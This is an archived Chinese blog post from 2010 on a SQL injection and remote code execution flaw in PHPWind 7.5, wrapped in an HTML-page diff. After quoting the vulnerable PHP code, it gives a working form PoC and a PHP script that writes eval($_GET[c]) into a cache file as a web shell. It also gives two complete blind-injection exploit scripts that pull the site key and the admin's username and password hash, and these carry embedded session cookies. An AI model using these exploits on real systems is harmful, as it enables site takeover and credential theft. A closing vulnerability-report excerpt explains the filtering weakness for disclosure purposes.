@@ -1,0 +1,633 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Phpwind 注入以及利用之一：远程代码执行</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Phpwind 注入以及利用之一：远程代码执行</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2010-09-05 21:32:13
+
+<br>
+
+浏览：6266
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Phpwind 注入以及利用之一：远程代码执行</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2010-09-05 21:32:13</span>
+<span class="meta_comments"><a href="articles-1358.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">6266</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">都是去年的东西了，拖啊拖，拖到今天9月份了，<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Fblog%2Findex.php%2Farchives%2F68%2F" target="_blank">http://www.oldjun.com/blog/index.php/archives/68/</a>文章底下我留了个铺垫...本来准备跟黑哥来个SOPW的专辑的...不过还没等我发，80sec的同学已经发出来了...那就算了，直接把注入以及利用写点blog吧...<br>
+<br>
+想说的几点：<br>
+<br>
+1.pw虽然过滤的很BT，但注入不止这一个点；<br>
+2.利用注入获取系统关键的db_siteownerid后，拿shell可以获得很大的帮助，包括这个代码执行，以及下面我要公布的上传；<br>
+3.去年我看原始的pw7.5的时候，也就是saiy没发布那个包含漏洞<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.80vul.com%2Fpwvul%2Fphpwind.txt" target="_blank">http://www.80vul.com/pwvul/phpwind.txt</a>的时候，都不需要db_siteownerid，也就是直接的代码执行。（于是显然...saiy牛也应该很早就发现这个漏洞了...）<br>
+<br>
+好了，先说注入，很明显很白痴的一个点，其实比代码执行好看多了，估计很多人就知道了，而且在很多版本中存在，如果不是过滤的严格一点，在pw7.5的sp3版本里可以update任意表的。<br>
+<br>
+看代码：<div id="code0"><pre><code class="php">...<br>
+} elseif ($action == 'pcdelimg') {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; InitGP(array('fieldname','pctype'));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; InitGP(array('tid','id'),2);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if (!$tid || !$id || !$fieldname || !$pctype) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; echo 'fail';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $id = (int)$id;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if ($pctype == 'topic') {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $tablename = GetTopcitable($id);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; } elseif ($pctype == 'postcate') {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $tablename = GetPcatetable($id);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $path = $db-&gt;get_value("SELECT $fieldname FROM $tablename WHERE tid=". pwEscape($tid));<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if (strpos($path,'..') !== false) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return false;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $lastpos = strrpos($path,'/') + 1;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $s_path = substr($path, 0, $lastpos) . 's_' . substr($path, $lastpos);<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if (!file_exists("$attachpath/$path")) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if (pwFtpNew($ftp,$db_ifftp)) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $ftp-&gt;delete($path);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $ftp-&gt;delete($s_path);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; pwFtpClose($ftp);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; } else {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; P_unlink("$attachdir/$path");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if (file_exists("$attachdir/$s_path")) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; P_unlink("$attachdir/$s_path");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $db-&gt;update("UPDATE $tablename SET $fieldname='' WHERE tid=". pwEscape($tid));<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo 'success';<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; ajax_footer();<br>
+} <br>
+...</code></pre></div>就是直接带进来，急死人（阿里的孩子）啦...我当年也针对db_siteownerid与管理员用户密码分别写了exp，不过注入的方法跟乌云里不一样。<br>
+<br>
+下面说远程代码执行，pw整体写缓存，一个函数pw_var_export打遍天下，让你几乎无可趁之机，不过uc的应用里写缓存的时候，对于key有点没当回事，于是$class[cid]被直接带进去了：<div id="code1"><pre><code class="php">...<br>
+function threadscateGory($classdb) {//生成帖子交换分类<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$classcache = "&lt;?php\r\n\$info_class=array(\r\n";<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;foreach ($classdb as $key =&gt; $class) {<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;!$class['ifshow'] &amp;&amp; $class['ifshow'] = '0';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$flag &amp;&amp; $info_class[$class['cid']]['ifshow'] &amp;&amp; $class['ifshow'] = '1';<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$class['name'] = str_replace(array('"',"'"),array("&amp;quot;","&amp;#39;"),$class['name']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$classcache .= "'$class[cid]'=&gt;".pw_var_export($class).",\r\n\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$classcache .= ");\r\n?&gt;";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;writeover(D_P."data/bbscache/info_class.php",$classcache);<br>
+&nbsp; &nbsp; }<br>
+...</code></pre></div>于是，直接写可执行脚本进缓存，生成shell在data/bbscache/info_class.php！没什么悬念了！<br>
+<br>
+贴个当年不需要db_siteid时候的poc：<div id="code2"><pre><code class="vb">&lt;form method="post" action="http://127.0.0.1/phpwind/pw_api.php" enctype="multipart/form-data"&gt;<br>
+text:&lt;input type="text" name="type" value="uc" size="80" /&gt;&lt;br&gt;<br>
+text:&lt;input type="text" name="mode" value="Other" size="80" /&gt;&lt;br&gt;<br>
+text:&lt;input type="text" name="method" value="threadscateGory" size="80" /&gt;&lt;br&gt;<br>
+text:&lt;textarea name="params"&gt;a:1:{s:4:"cid'";a:1:{s:4:"cid'";a:1:{s:3:"cid";s:16:"1');phpinfo();/*";}}}&lt;/textarea&gt;&lt;br&gt;<br>
+text:&lt;input type="text" name="sig" value="7a7f6173632485b4c3e6d3671da683a3" size="80" /&gt;&lt;br&gt;<br>
+&lt;input type="submit" name="submit" value="提交" class="submit" /&gt;&lt;/td&gt;<br>
+&lt;/form&gt;</code></pre></div>再贴个修改版本的：<br>
+<br>
+放在可以执行php的web目录里访问，如果是老的不需要siteownerid的版本，提交参数type=uc，否则只需修改$db_siteownerid...<div id="code3"><pre><code class="php">&lt;?php<br>
+$pwurl='http://www.oldjun.com/phpwind';<br>
+$db_siteownerid='e82d4e6ede11349c421f1b43fd1f9333';<br>
+<br>
+$arg='';<br>
+$request = array();<br>
+$request['mode'] = 'Other';<br>
+$request['method'] = 'threadscateGory';<br>
+$request['params'] = 'a:1:{s:3:"cid";a:1:{s:3:"cid";a:1:{s:3:"cid";s:21:"\'.eval($_GET[c]).\'abc";}}}';<br>
+//$request['params'] = 'a:1:{s:4:"cid\'";a:1:{s:4:"cid\'";a:1:{s:3:"cid";s:16:"1\');phpinfo();/*";}}}';//以前的poc<br>
+if($_GET['type']==uc){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $request['type'] = 'uc';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $db_siteownerid='';<br>
+}else{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $request['type'] = 'app';<br>
+}<br>
+$request = strips($request);<br>
+ksort($request);<br>
+reset($request);<br>
+foreach ($request as $key =&gt; $value) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if ($value &amp;&amp; $key != 'sig') {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $arg .= "$key=$value&amp;";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}<br>
+<br>
+$arg.='sig='.md5($arg.$db_siteownerid);<br>
+<br>
+echo file_get_contents("$pwurl/pw_api.php?".$arg);<br>
+echo "\r\nSend OK!\r\n";<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; function strips($param) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if (is_array($param)) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; foreach ($param as $key =&gt; $value) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $param[$key] = strips($value);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; } else {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $param = stripslashes($param);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return $param;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+?&gt;</code></pre></div>贴几个注入的exp，一个是获取db_siteid的，一个获取管理员用户名密码的，由于需要登录，没写成自动获取cookie的，需要大家自行修改cookie与user_agent！<br>
+<br>
+获取db_siteid：<div id="code4"><pre><code class="php">&lt;?<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+PHPWind v7.5&nbsp;&nbsp;"ajax" SQL injection/db_siteid credentials disclosure exploit<br>
+BY oldjun([url]www.oldjun.com[/url])<br>
+--------------------------------------------------------------------------------<br>
+');<br>
+<br>
+if ($argc&lt;3) {<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+Usage: php '.$argv[0].' host path<br>
+host: target server (ip/hostname),without"http://"<br>
+path: path to phpwind<br>
+Example:<br>
+php '.$argv[0].' localhost / <br>
+--------------------------------------------------------------------------------<br>
+');<br>
+die;<br>
+}<br>
+<br>
+function getrand($i)<br>
+{<br>
+ for($j=0;$j&lt;=$i-1;$j++)<br>
+ {<br>
+&nbsp;&nbsp;srand((double)microtime()*1000000);<br>
+&nbsp;&nbsp;$randname=rand(!$j ? 1: 0,9);<br>
+&nbsp;&nbsp;$randnum.=$randname;<br>
+ }<br>
+ return $randnum;<br>
+}<br>
+<br>
+function sendpacketii($packet)<br>
+{<br>
+global&nbsp;&nbsp;$host, $html;<br>
+$ock=fsockopen(gethostbyname($host),'80');<br>
+if (!$ock) {<br>
+echo 'No response from '.$host; die;<br>
+}<br>
+fputs($ock,$packet);<br>
+$html='';<br>
+while (!feof($ock)) {<br>
+$html.=fgets($ock);<br>
+}<br>
+fclose($ock);<br>
+}<br>
+<br>
+$host=$argv[1];<br>
+$path=$argv[2];<br>
+$prefix="pw_";<br>
+<br>
+//modify cookie and agent<br>
+$cookie="ac5bf_c_stamp=1262249995; ac5bf_lastpos=index; ac5bf_winduser=BlECAj4BBQYLCgUAVAMBVAUDAgVUBQMFD1YHWVRdU1ZUVwZXAm8%3D; ac5bf_ck_info=%2F%09; ac5bf_lastvisit=0%091262249995%09%2Findex.php%3Fu%3D2418; ac5bf_olid=12331; ac5bf_ipstate=1262249995; lstat_bc_1321047=25108016803970909784; lstat_ss_1321047=1_1262278680_3261065129";<br>
+$useragent="Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0; Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1) ;oldjun; .NET CLR 2.0.50727)";<br>
+<br>
+if (($path[0]&lt;&gt;'/') or ($path[strlen($path)-1]&lt;&gt;'/'))<br>
+{echo 'Error... check the path!'; die;}<br>
+<br>
+/*get&nbsp; &nbsp;$prefix*/<br>
+$packet ="GET ".$path."pw_ajax.php?action=pcdelimg&amp;pctype=topic&amp;id=1 HTTP/1.0\r\n";<br>
+$packet.="User-Agent: ".$useragent."\r\n";<br>
+$packet.="Host: ".$host."\r\n";<br>
+$packet.="Cookie: ".$cookie."\r\n";<br>
+$packet.="Connection: Close\r\n\r\n";<br>
+sendpacketii($packet);<br>
+if (eregi("in your SQL syntax",$html))<br>
+{<br>
+$temp=explode("FROM ",$html);<br>
+if(isset($temp[1])){$temp2=explode("topicvalue1",$temp[1]);}<br>
+if($temp2[0])<br>
+$prefix=$temp2[0];<br>
+echo "[+]prefix -&gt; ".$prefix."\n";<br>
+echo "[~]exploting now,plz waiting\r\n";<br>
+}else{<br>
+die("Wrong path or not Login!!!\r\n".$html);<br>
+}<br>
+<br>
+/*get db_siteid*/<br>
+$chars[0]=0;//null<br>
+$chars=array_merge($chars,range(30,39)); //hex-numbers<br>
+$chars=array_merge($chars,range(61,66));//hex- a-f letters<br>
+$db_siteid="";$str="";$sql="";<br>
+while (strlen($db_siteid)&lt;32)<br>
+{<br>
+for ($i=30; $i&lt;=66; $i++)<br>
+{<br>
+if (in_array($i,$chars))<br>
+{<br>
+$sql="0x".$str.$i."25";<br>
+$packet ="GET ".$path."pw_ajax.php?action=pcdelimg&amp;fieldname=db_name/**/from/**/".$prefix."config/**/where/**/db_name/**/like/**/0x64625F736974656964/**/and/**/db_value/**/like/**/".$sql."/**/union/**/select/**/0x312E2E31%23&amp;id=1 HTTP/1.0\r\n";<br>
+$packet.="Host: ".$host."\r\n";<br>
+$packet.="User-Agent: ".$useragent."\r\n";<br>
+$packet.="Cookie: ".$cookie."\r\n";<br>
+$packet.="Connection: Close\r\n\r\n";<br>
+sendpacketii($packet);<br>
+//die($html);<br>
+if (!eregi("fail",$html))<br>
+{<br>
+$str=$str.$i;<br>
+$db_siteid.=hex2asc($i);<br>
+echo"[+]pwd:".$db_siteid."\r\n";break;}<br>
+}<br>
+if ($i==66) {die("Exploit failed...");}<br>
+}<br>
+}<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+[+]db_siteid -&gt; '.$db_siteid.'<br>
+--------------------------------------------------------------------------------<br>
+');<br>
+function is_hash($hash)<br>
+{<br>
+if (ereg("^[a-f0-9]{32}",trim($hash))) {return true;}<br>
+else {return false;}<br>
+}<br>
+if (is_hash($db_siteid)) {echo "Exploit succeeded...";}<br>
+else {echo "Exploit failed...";}<br>
+<br>
+function hex2asc($str) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $str = join('',explode('\x',$str));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $len = strlen($str);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for ($i=0;$i&lt;$len;$i+=2) $data.=chr(hexdec(substr($str,$i,2)));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return $data;<br>
+}<br>
+function asc2hex($str){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $hex=base_convert($str,10,16);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return strlen($hex)==2?$hex:"0".$hex;<br>
+}<br>
+?&gt;</code></pre></div>获取管理员用户名密码：<div id="code5"><pre><code class="php">&lt;?<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+PHPWind v7.5&nbsp;&nbsp;"ajax" SQL injection/admin credentials disclosure exploit<br>
+BY oldjun([url]www.oldjun.com[/url])<br>
+--------------------------------------------------------------------------------<br>
+');<br>
+<br>
+if ($argc&lt;4) {<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+Usage: php '.$argv[0].' host path<br>
+host: target server (ip/hostname),without"http://"<br>
+path: path to phpwind<br>
+Example:<br>
+php '.$argv[0].' localhost / 1<br>
+--------------------------------------------------------------------------------<br>
+');<br>
+die;<br>
+}<br>
+<br>
+function getrand($i)<br>
+{<br>
+ for($j=0;$j&lt;=$i-1;$j++)<br>
+ {<br>
+&nbsp;&nbsp;srand((double)microtime()*1000000);<br>
+&nbsp;&nbsp;$randname=rand(!$j ? 1: 0,9);<br>
+&nbsp;&nbsp;$randnum.=$randname;<br>
+ }<br>
+ return $randnum;<br>
+}<br>
+<br>
+function sendpacketii($packet)<br>
+{<br>
+global&nbsp;&nbsp;$host, $html;<br>
+$ock=fsockopen(gethostbyname($host),'80');<br>
+if (!$ock) {<br>
+echo 'No response from '.$host; die;<br>
+}<br>
+fputs($ock,$packet);<br>
+$html='';<br>
+while (!feof($ock)) {<br>
+$html.=fgets($ock);<br>
+}<br>
+fclose($ock);<br>
+}<br>
+<br>
+$host=$argv[1];<br>
+$path=$argv[2];<br>
+$uid=$argv[3];<br>
+$prefix="pw_";<br>
+<br>
+//modify cookie and agent<br>
+$cookie="admin_att=att; tl0_sid=8A7JT5; 744aa_lastpos=other; 744aa_ol_offset=97; 744aa_ipstate=1262920914; 744aa_threadlog=%2C2%2C; 744aa_readlog=%2C91%2C96%2C; 744aa_AdminUser=CQMOUV1WA1EBBD1ZAQwIXW8BCFMNUVIGBQQDUQUJVgRZBQIHWlIPAVEHUlUBUQBeUWg%3D; 744aa_admin_att=watermark;&nbsp;&nbsp;744aa_jobpop=0; 744aa_winduser=CTgMBgBRVlEAAwcNVgcFAQQKWgEMBwAFBQdSAgVZA1dTAG8%3D; 744aa_ck_info=%2F%09";<br>
+$useragent="Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0; Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1) ;oldjun; .NET CLR 2.0.50727)";<br>
+<br>
+if (($path[0]&lt;&gt;'/') or ($path[strlen($path)-1]&lt;&gt;'/'))<br>
+{echo 'Error... check the path!'; die;}<br>
+<br>
+/*get&nbsp; &nbsp;$prefix*/<br>
+$packet ="GET ".$path."pw_ajax.php?action=pcdelimg&amp;pctype=topic&amp;id=1 HTTP/1.0\r\n";<br>
+$packet.="User-Agent: ".$useragent."\r\n";<br>
+$packet.="Host: ".$host."\r\n";<br>
+$packet.="Cookie: ".$cookie."\r\n";<br>
+$packet.="Connection: Close\r\n\r\n";<br>
+sendpacketii($packet);<br>
+if (eregi("in your SQL syntax",$html))<br>
+{<br>
+$temp=explode("FROM ",$html);<br>
+if(isset($temp[1])){$temp2=explode("topicvalue1",$temp[1]);}<br>
+if($temp2[0])<br>
+$prefix=$temp2[0];<br>
+echo "[+]prefix -&gt; ".$prefix."\n";<br>
+echo "[~]exploting now,plz waiting\r\n";<br>
+}else{<br>
+die("Wrong path or not Login!!!\r\n".$html);<br>
+}<br>
+<br>
+/*get password*/<br>
+$chars[0]=0;//null<br>
+$chars=array_merge($chars,range(30,39)); //hex-numbers<br>
+$chars=array_merge($chars,range(61,66));//hex- a-f letters<br>
+$password="";$str="";$sql="";<br>
+while (strlen($password)&lt;32)<br>
+{<br>
+for ($i=30; $i&lt;=66; $i++)<br>
+{<br>
+if (in_array($i,$chars))<br>
+{<br>
+$sql="0x".$str.$i."25";<br>
+$packet ="GET ".$path."pw_ajax.php?action=pcdelimg&amp;fieldname=username/**/from/**/".$prefix."members/**/where/**/uid/**/like/**/".$uid."/**/and/**/password/**/like/**/".$sql."/**/union/**/select/**/0x312E2E31%23&amp;id=1 HTTP/1.0\r\n";<br>
+$packet.="Host: ".$host."\r\n";<br>
+$packet.="User-Agent: ".$useragent."\r\n";<br>
+$packet.="Cookie: ".$cookie."\r\n";<br>
+$packet.="Connection: Close\r\n\r\n";<br>
+sendpacketii($packet);<br>
+//die($html);<br>
+if (!eregi("fail",$html))<br>
+{<br>
+$str=$str.$i;<br>
+$password.=hex2asc($i);<br>
+echo"[+]pwd:".$password."\r\n";break;}<br>
+}<br>
+if ($i==66) {die("Exploit failed...");}<br>
+}<br>
+}<br>
+<br>
+/*get username*/<br>
+$j=0;$username="";$str="";$sql="";<br>
+while (!strstr($username,chr(0)))<br>
+{<br>
+for ($i=0; $i&lt;=255; $i++)<br>
+{<br>
+$j=asc2hex($i);<br>
+if($j!=25){<br>
+$sql="0x".$str.$j."25";<br>
+$packet ="GET ".$path."pw_ajax.php?action=pcdelimg&amp;fieldname=username/**/from/**/".$prefix."members/**/where/**/uid/**/like/**/".$uid."/**/and/**/username/**/like/**/".$sql."/**/union/**/select/**/0x312E2E31%23&amp;id=1 HTTP/1.0\r\n";<br>
+$packet.="Host: ".$host."\r\n";<br>
+$packet.="User-Agent: ".$useragent."\r\n";<br>
+$packet.="Cookie: ".$cookie."\r\n";<br>
+$packet.="Connection: Close\r\n\r\n";<br>
+sendpacketii($packet);<br>
+if (!eregi("fail",$html))<br>
+{<br>
+$str=$str.$j;<br>
+$username.=strtolower(hex2asc($j));<br>
+echo"[+]username:".$username."\r\n";break;}<br>
+}<br>
+if ($i==255) {echo "Finished...\r\n";$over=1;}<br>
+}<br>
+if($over==1){break;}<br>
+}<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+[+]username -&gt; '.$username.'<br>
+[+]password(md5 32λ) -&gt; '.$password.'<br>
+--------------------------------------------------------------------------------<br>
+');<br>
+function is_hash($hash)<br>
+{<br>
+if (ereg("^[a-f0-9]{32}",trim($hash))) {return true;}<br>
+else {return false;}<br>
+}<br>
+if (is_hash($password)) {echo "Exploit succeeded...";}<br>
+else {echo "Exploit failed...";}<br>
+<br>
+function hex2asc($str) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $str = join('',explode('\x',$str));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $len = strlen($str);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for ($i=0;$i&lt;$len;$i+=2) $data.=chr(hexdec(substr($str,$i,2)));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return $data;<br>
+}<br>
+function asc2hex($str){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $hex=base_convert($str,10,16);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return strlen($hex)==2?$hex:"0".$hex;<br>
+}<br>
+?&gt;</code></pre></div>---------------------------------------分割线------------------------------------------<br>
+<br>
+早上回公司早以前的exp，看到以前一份文档，才想起来，注入漏洞已经于2010年1月18日提交国家漏洞库，下面是当时的标准文档的部分内容：<br>
+<br>
+<strong>一、漏洞介绍</strong><br>
+1．漏洞介绍<br>
+PHPWind 7.5版本中的pw_ajax.php文件中当action为pcdelimg时，$fieldname未进行有效过滤，可以任意构造数据进行提交，从而造成SQL注入漏洞。<br>
+<br>
+2．漏洞危害(危害等级高)<br>
+PHPWind 7.5版本，可以通过注入获取管理员用户名以及密码，从而获取网站的控制权。<br>
+<br>
+<strong>二、漏洞细节</strong><br>
+1、&nbsp; &nbsp; &nbsp; &nbsp; Pw_ajax.php文件：<div id="code6"><pre><code class="php">//漏洞出现下$action 为pcdelimg的时候，某些用户提交的变量，程序没有进行充分过滤，而直接带入查询，导致SQL注入。<br>
+<br>
+elseif ($action == 'pcdelimg') {<br>
+InitGP(array('fieldname','pctype'));//获取提交的fieldname值<br>
+InitGP(array('tid','id'),2);<br>
+if (!$tid || !$id || !$fieldname || !$pctype) {<br>
+echo 'fail';<br>
+}<br>
+$id = (int)$id;<br>
+if ($pctype == 'topic') {<br>
+$tablename = GetTopcitable($id);<br>
+} elseif ($pctype == 'postcate') {<br>
+$tablename = GetPcatetable($id);<br>
+}<br>
+<br>
+$path = $db-&gt;get_value("SELECT $fieldname FROM $tablename WHERE tid=". pwEscape($tid));//直接带入数据库查询<br>
+<br>
+if (strpos($path,'..') !== false) {<br>
+return false;<br>
+}<br>
+$lastpos = strrpos($path,'/') + 1;<br>
+$s_path = substr($path, 0, $lastpos) . 's_' . substr($path, $lastpos);<br>
+<br>
+if (!file_exists("$attachpath/$path")) {<br>
+if (pwFtpNew($ftp,$db_ifftp)) {<br>
+$ftp-&gt;delete($path);<br>
+$ftp-&gt;delete($s_path);<br>
+pwFtpClose($ftp);<br>
+}<br>
+} else {<br>
+P_unlink("$attachdir/$path");<br>
+if (file_exists("$attachdir/$s_path")) {<br>
+P_unlink("$attachdir/$s_path");<br>
+}<br>
+}<br>
+<br>
+$db-&gt;update("UPDATE $tablename SET $fieldname='' WHERE tid=". pwEscape($tid));<br>
+<br>
+echo 'success';<br>
+<br>
+ajax_footer();<br>
+}</code></pre></div>2、&nbsp; &nbsp; &nbsp; &nbsp; 虽然程序有过滤，但是还是可以通过盲注绕过：<div id="code7"><pre><code class="php">//首先看看require文件夹下的common.php文件，提交的变量通过InitGP函数获得，从函数可以看到InitGP获取的是GET或者POST提交的内容。<br>
+function InitGP($keys,$method=null,$cvtype=1){//0=null,1=Char_cv,2=int<br>
+//Copyright (c) 2003-09 PHPWind<br>
+!is_array($keys) &amp;&amp; $keys = array($keys);<br>
+foreach ($keys as $key) {<br>
+if ($key == 'GLOBALS') continue;<br>
+$GLOBALS[$key] = NULL;<br>
+if ($method != 'P' &amp;&amp; isset($_GET[$key])) {<br>
+$GLOBALS[$key] = $_GET[$key];<br>
+} elseif ($method != 'G' &amp;&amp; isset($_POST[$key])) {<br>
+$GLOBALS[$key] = $_POST[$key];<br>
+}<br>
+if (isset($GLOBALS[$key]) &amp;&amp; !empty($cvtype) || $cvtype==2) {<br>
+$GLOBALS[$key] = Char_cv($GLOBALS[$key],$cvtype==2,true);<br>
+}<br>
+}<br>
+}<br>
+//再看看根目录下的global.php文件，里面使用Checkvar函数对用户提交的GET与POST变量进行了处理。<br>
+foreach ($_POST as $_key =&gt; $_value) {<br>
+if (!in_array($_key,array('atc_content','atc_title','prosign','pwuser','pwpwd'))) {<br>
+CheckVar($_POST[$_key]);<br>
+}<br>
+}<br>
+foreach ($_GET as $_key =&gt; $_value) {<br>
+CheckVar($_GET[$_key]);<br>
+}<br>
+//最后再看看require下common.php里的CheckVar函数，可以看到只是处理了一部分符号。<br>
+function CheckVar(&amp;$var) {<br>
+if (is_array($var)) {<br>
+foreach ($var as $key =&gt; $value) {<br>
+CheckVar($var[$key]);<br>
+}<br>
+} elseif (P_W != 'admincp') {<br>
+$var = str_replace(array('..',')','&lt;','='),array('&amp;#46;&amp;#46;','&amp;#41;','&amp;#60;','&amp;#61;'),$var);<br>
+} elseif (str_replace(array('&lt;iframe','&lt;meta','&lt;script'),'',$var)!=$var) {<br>
+global $basename;<br>
+$basename = 'javascript:history.go(-1);';<br>
+adminmsg('word_error');<br>
+}<br>
+}</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
